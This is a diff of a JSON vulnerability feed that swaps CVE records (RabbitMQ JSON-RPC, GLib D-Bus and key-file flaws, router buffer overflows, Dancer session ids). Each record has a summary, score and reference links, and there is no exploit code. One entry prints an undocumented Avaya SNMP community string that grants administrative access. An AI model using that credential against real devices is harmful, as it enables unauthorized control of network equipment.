(`com.rabbitmq.tools.jsonrpc`) with the default `DefaultJsonRpcMapper` are affected. `DefaultJsonRpcMapper` and `JSONReader` are deprecated in favour of `JacksonJsonRpcMapper`, but both still ship and remain the default when no mapper is supplied. The fix is to stop both loops at `CharacterIterator.DONE`.",
-      "cvssScore": 4.9,
-      "severity": "Medium",
-      "published": "2026-10-07",
-      "modified": "2026-10-07",
-      "cwe": {
-        "cwe_id": "CWE-835",
-        "name": "Loop with Unreachable Exit Condition ('Infinite Loop')"
-      },
-      "references": [
-        "https://github.com/rabbitmq/rabbitmq-java-client/security/advisories/GHSA-cqgh-8p3p-mx4m",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-106121",
-        "https://github.com/rabbitmq/rabbitmq-java-client/pull/2100",
-        "https://github.com/rabbitmq/rabbitmq-java-client/commit/25fad817291feff3195c32620117d295598f8b41",
-        "https://github.com/rabbitmq/rabbitmq-java-client/releases/tag/v5.37.0"
-      ],
-      "vulnerableProducts": [
-        "com.rabbitmq:amqp-client maven"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-1410",
-      "summary": "PHP remote file inclusion vulnerability in email.php (aka email.php3) in Cedric Email Reader 0.2 and 0.3 allows remote attackers to execute arbitrary PHP code via the cer_skin parameter.",
-      "cvssScore": 6.8,
-      "severity": "Medium",
       "published": "2003-12-31",
       "modified": null,
-      "cwe": "CWE-94",
+      "cwe": "CWE-120",
       "references": [
-        "http://secunia.com/advisories/8024",
-        "http://www.osvdb.org/5487",
-        "http://www.securityfocus.com/archive/1/311173",
-        "http://www.securityfocus.com/bid/6818",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/11278"
+        "http://marc.info/?l=bugtraq&m=107064887507504&w=2",
+        "http://marc.info/?l=bugtraq&m=107090601705839&w=2",
+        "http://secunia.com/advisories/10385/",
+        "http://www.securiteam.com/unixfocus/5FP0C1FCAW.html",
+        "http://www.securityfocus.com/bid/9871"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0932",
-      "summary": "Buffer overflow in omega-rpg 0.90 allows local users to execute arbitrary code via a long (1) command line or (2) environment variable.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2003-12-15",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.debian.org/security/2003/dsa-400",
-        "http://www.debian.org/security/2003/dsa-400"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0936",
-      "summary": "Symantec PCAnywhere 10.x and 11, when started as a service, allows attackers to gain SYSTEM privileges via the help interface using AWHOST32.exe.",
-      "cvssScore": 7.2,
+      "id": "CVE-2002-1202",
+      "summary": "Unknown vulnerability in routed for HP Tru64 UNIX V4.0F through V5.1A allows local and remote attackers to read arbitrary files.",
+      "cvssScore": 7.5,
       "severity": "High",
-      "published": "2003-12-15",
+      "published": "2002-10-28",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=106875764826251&w=2",
-        "http://marc.info/?l=bugtraq&m=106876107330752&w=2",
-        "http://securityresponse.symantec.com/avcenter/security/Content/2003.11.13.html",
-        "http://marc.info/?l=bugtraq&m=106875764826251&w=2",
-        "http://marc.info/?l=bugtraq&m=106876107330752&w=2"
+        "http://archives.neohapsis.com/archives/tru64/2002-q4/0002.html",
+        "http://www.iss.net/security_center/static/10316.php",
+        "http://www.securityfocus.com/bid/5913",
+        "http://archives.neohapsis.com/archives/tru64/2002-q4/0002.html",
+        "http://www.iss.net/security_center/static/10316.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0937",
-      "summary": "SCO UnixWare 7.1.1, 7.1.3, and Open UNIX 8.0.0 allows local users to bypass protections for the \"as\" address space file for a process ID (PID) by obtaining a procfs file descriptor for the file and calling execve() on a setuid or setgid program, which leaves the descriptor open to the user.",
-      "cvssScore": 4.6,
+      "id": "CVE-2002-1203",
+      "summary": "IBM SecureWay Firewall before 4.2.2 performs extra processing before determining that a packet is invalid and dropping it, which allows remote attackers to cause a denial of service (resource exhaustion) via a flood of malformed TCP packets without any flags set.",
+      "cvssScore": 5,
       "severity": "Medium",
-      "published": "2003-12-15",
+      "published": "2002-10-28",
       "modified": null,
-      "cwe": null,
+      "cwe": "CWE-399",
       "references": [
-        "ftp://ftp.sco.com/pub/updates/UnixWare/CSSA-2003-SCO.32/CSSA-2003-SCO.32.txt",
-        "http://marc.info/?l=bugtraq&m=106865297403687&w=2",
-        "http://www.texonet.com/advisories/TEXONET-20031024.txt",
-        "ftp://ftp.sco.com/pub/updates/UnixWare/CSSA-2003-SCO.32/CSSA-2003-SCO.32.txt",
-        "http://marc.info/?l=bugtraq&m=106865297403687&w=2"
+        "http://marc.info/?l=bugtraq&m=103417988503398&w=2",
+        "http://www.iss.net/security_center/static/10249.php",
+        "http://www.securityfocus.com/bid/5924",
+        "http://marc.info/?l=bugtraq&m=103417988503398&w=2",
+        "http://www.iss.net/security_center/static/10249.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0938",
-      "summary": "vos24u.c in SAP database server (SAP DB) 7.4.03.27 and earlier allows local users to gain SYSTEM privileges via a malicious \"NETAPI32.DLL\" in the current working directory, which is found and loaded by SAP DB before the real DLL, as demonstrated using the SQLAT stored procedure.",
-      "cvssScore": 7.2,
+      "id": "CVE-2026-58015",
+      "summary": "A flaw was found in GLib. The D-Bus client-side implementation of the DBUS_COOKIE_SHA1 SASL authentication mechanism does not validate the cookie_context parameter received from the server. A malicious D-Bus server can supply a cookie_context containing path traversal sequences, causing the client to read an arbitrary file and exfiltrate sensitive data by verifying guessed file contents against a generated hash.",
+      "cvssScore": 5.8,
+      "severity": "Medium",
+      "published": "2026-06-30",
+      "modified": "2026-10-02",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-58015",
+        "https://access.redhat.com/errata/RHSA-2026:49512",
+        "https://access.redhat.com/errata/RHSA-2026:73909",
+        "https://access.redhat.com/errata/RHSA-2026:73929",
+        "https://access.redhat.com/errata/RHSA-2026:73930"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-58014",
+      "summary": "A flaw was found in GLib. An off-by-one error can occur in the g_key_file_get_locale_string_list function in the gkeyfile.c file when loading a key file with an empty value. This flaw can cause an out-of-bounds access of 1 byte or a denial of service when the out-of-bounds access crosses a page boundary.",
+      "cvssScore": 6.4,
+      "severity": "Medium",
+      "published": "2026-06-30",
+      "modified": "2026-10-02",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-58014",
+        "https://access.redhat.com/errata/RHSA-2026:73859",
+        "https://access.redhat.com/errata/RHSA-2026:73909",
+        "https://access.redhat.com/errata/RHSA-2026:73929",
+        "https://access.redhat.com/errata/RHSA-2026:73930"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-16118",
+      "summary": "A flaw was found in xdgmime. A heap-based buffer overflow can be triggered in _xdg_mime_magic_parse_magic_line() in the xdgmimemagic.c file on little-endian systems when an attacker-controlled MIME magic file in a user-writable XDG data location (e.g., in the $XDG_DATA_HOME/mime/magic path) is parsed by an application performing MIME type detection (e.g., via g_content_type_guess()). When performing byte-swap, incorrect pointer arithmetic on the write side causes an out-of-bounds write of 2 bytes, resulting in an application crash or memory corruption.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-07-17",
+      "modified": "2026-10-02",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-16118",
+        "https://access.redhat.com/errata/RHSA-2026:64799",
+        "https://access.redhat.com/errata/RHSA-2026:74362",
+        "https://access.redhat.com/errata/RHSA-2026:74363",
+        "https://access.redhat.com/errata/RHSA-2026:74364"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-58016",
+      "summary": "A flaw was found in GLib. A state confusion issue exists in g_dbus_node_info_new_for_xml() in the gio/gdbusintrospection.c file when processing malformed D-Bus introspection XML, specifically with a <node> element nested within other elements like <method>, <signal>, <property> or <arg>. This issue can cause an unsigned integer overflow and lead to an out-of-bounds read, resulting in a denial of service.",
+      "cvssScore": 8.1,
       "severity": "High",
-      "published": "2003-12-15",
+      "published": "2026-06-30",
+      "modified": "2026-10-02",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-58016",
+        "https://access.redhat.com/errata/RHSA-2026:42063",
+        "https://access.redhat.com/errata/RHSA-2026:72475",
+        "https://access.redhat.com/errata/RHSA-2026:72476",
+        "https://access.redhat.com/errata/RHSA-2026:72502"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1448",
+      "summary": "An undocumented SNMP read/write community string ('NoGaH$@!') in Avaya P330, P130, and M770-ATM Cajun products allows remote attackers to gain administrative privileges.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-07-08",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.atstake.com/research/advisories/2003/a111703-1.txt",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/13765",
-        "http://www.atstake.com/research/advisories/2003/a111703-1.txt",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/13765"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0519.html",
+        "http://support.avaya.com/security/Unauthorized_SNMP/index.jhtml",
+        "http://www.iss.net/security_center/static/9769.php",
+        "http://www.securityfocus.com/bid/5396",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0519.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-129353",
+      "summary": "A vulnerability was detected in D-Link DIR-600L 2.17/2.17b02. Affected by this vulnerability is the function authenticationcgi_main of the file authentication.cgi. Performing a manipulation of the argument id/password results in stack-based buffer overflow. Remote exploitation of the attack is possible. The exploit is now public and may be used.",
+      "cvssScore": 9.3,
+      "severity": "Critical",
+      "published": "2026-11-15",
+      "modified": "2026-11-15",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-129353",
+        "https://github.com/ruanyi101/router-firmware-security-advisories/blob/main/router-firmware-GitHub-advisories/advisories/D-Link-DIR-600L-authentication-cgi.md",
+        "https://vuldb.com/cve/CVE-2026-129353",
+        "https://vuldb.com/submit/1043523",
+        "https://vuldb.com/vuln/437416"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2015-10149",
+      "summary": "Dancer versions before 1.3400 for Perl pass unvalidated session ids from the session cookie to the session engine.\n\nread_session_id returns the cookie value as the session id without checking its characters, and Dancer hands it to the session engine to load the session.\n\nA remote attacker may cause path traversal or injection in a session engine that uses the id in a file path, cache command or query without checking it.",
+      "cvssScore": null,
+      "severity": "Unknown",
+      "published": "2026-11-14",
+      "modified": "2026-11-15",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2015-10149",
+        "https://github.com/PerlDancer/Dancer/issues/1117",
+        "https://github.com/PerlDancer/Dancer/issues/1118",
+        "https://github.com/PerlDancer/Dancer/pull/1172",
+        "https://github.com/PerlDancer/Dancer/commit/5a68fddbaef903fd3bd58517ce585cde986716e4.patch"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-129352",
+      "summary": "A vulnerability was detected in TRENDnet TEW-657BRM 1.00.1. This issue affects some unknown processing of the file /usr/sbin/upgrade_flash.cgi. Performing a manipulation of the argument boundary results in stack-based buffer overflow. The attack is possible to be carried out remotely. The exploit is now public and may be used. The vendor explains: \"\"I am not able to confirm if such vulnerability exists as the product has been EOL for more than 15 years. We will send out an announcement letting customers know.\"",
+      "cvssScore": 6.4,
+      "severity": "Medium",
+      "published": "2026-11-15",
+      "modified": "2026-11-15",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-129352",
+        "https://github.com/ruanyi101/router-firmware-security-advisories/blob/main/router-firmware-GitHub-advisories/advisories/TRENDnet-TEW-657BRM-upgrade_flash.md",
+        "https://vuldb.com/cve/CVE-2026-129352",
+        "https://vuldb.com/submit/1043522",
+        "https://vuldb.com/vuln/437398"
       ],
       "vulnerableProducts": [],
       "isExploited": false
